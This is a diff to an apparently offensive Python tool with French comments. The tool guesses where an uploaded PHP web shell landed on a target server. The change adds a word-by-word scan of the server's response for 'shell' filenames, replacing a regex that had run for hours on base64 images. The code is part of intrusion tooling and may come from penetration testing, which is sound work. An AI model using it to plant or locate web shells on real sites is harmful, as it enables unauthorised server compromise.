@@ -38,6 +38,14 @@ VARIANTS = [
 GUESS_DIRS = ("", "uploads/", "upload/", "files/", "media/", "images/", "assets/uploads/")
 # Un nom de fichier que le serveur renvoie dans sa réponse (souvent le vrai chemin stocké)
 NAME_RE = re.compile(r'(?:https?://[\w.\-]+(?::\d+)?)?[\w.\-/]*shell[\w.\-]*\.(?:php\w*|pht\w*|phar|jpg)', re.I)
+_PATH_WORD = re.compile(r"[\w./:\-]+")
+
+
+def told_names(resp_text: str) -> list[str]:
+    """Les noms de fichier « shell » de la réponse. Cherchés mot par mot : sur toute la page, une image
+    en base64 faisait tourner la recherche pendant des heures."""
+    text = resp_text.replace("\\/", "/")                              # JSON de PHP : « \/uploads\/x »
+    return [m for w in _PATH_WORD.findall(text) if len(w) <= 512 and "shell" in w.lower() for m in NAME_RE.findall(w)]
 
 
 def token() -> str:
@@ -80,7 +88,7 @@ def send_multipart(op, url: str, body: bytes, content_type: str, timeout: float 
 def guesses(page: str, upload_dir: str, resp_text: str, filename: str) -> list[str]:
     """Chemins probables du fichier déposé : celui deviné par l'opérateur d'abord, puis les usuels,
     avec chaque nom de fichier que la réponse du serveur a pu révéler."""
-    told = NAME_RE.findall(resp_text.replace("\\/", "/"))              # JSON de PHP : « \/uploads\/x »
+    told = told_names(resp_text)
     host = urlsplit(page).netloc
     # Chemin complet annoncé par le serveur : pris tel quel, jamais vers un autre hôte
     full = [u for u in (urljoin(page, n) for n in told if n.startswith(("/", "http"))) if urlsplit(u).netloc == host]
